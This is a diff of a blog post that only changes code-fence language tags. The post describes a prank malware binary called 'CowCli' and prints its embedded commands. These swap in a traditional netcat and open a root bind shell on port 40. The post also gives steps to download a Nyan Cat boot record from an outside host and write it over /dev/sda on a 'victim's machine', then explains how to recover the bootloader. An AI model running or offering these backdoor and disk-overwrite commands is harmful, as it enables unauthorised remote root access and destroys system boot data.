@@ -15,7 +15,7 @@ After the <a href="/2012/10/01/nyan_story.html">Nyan Cat Hack</a>, I wanted to l
 
 CowCli, the malicious binary, had a simple set of NetCat commands embedded within it that allowed terminal access into the victim’s machine. When CowCli is run, it behaves as intended along with executing the following code on the victim’s computer: This code can be executed stand alone from the command line.
 
-```
+```bash
 sudo rm /etc/alternatives/nc && sudo ln -s /bin/nc.traditional /etc/alternatives/nc
 sudo nc -l -p 40 -e /bin/sh 
 ```
@@ -34,7 +34,7 @@ Once you have root access to a remote computer, you can do anything you want wit
 
 To overwrite the bootloader of the victim’s machine with Nyan Cat, follow these steps from the victims machine.
 
-```
+```bash
 wget https://minemu.org/nyanmbr/nyan.mbr
 dd if=nyan.mbr of=/dev/sda
 ```
@@ -45,7 +45,7 @@ Now, give the machine a restart and check out how it behaves!!
 
 To recover the bootloader, continue on. The first thing we need to do is boot from a LiveCD. For Ubuntu, this is as simple as popping in the disk or .iso file used to install the machine. Reboot the victim’s machine, press the key to open the BIOS menu, and find the option that lets you boot from the CD rom drive. You can either boot into the operating system directly off the CD or sometimes there’s an option to load up a terminal without booting all the way into the OS. Either way, get to a terminal window and follow the rest of the instructions. I learned the next steps here.
 
-```
+```bash
 mkdir /mnt/myroot
 sudo mount /dev/sda1 /mnt/myroot
 sudo mount --bind /dev /mnt/myroot/dev
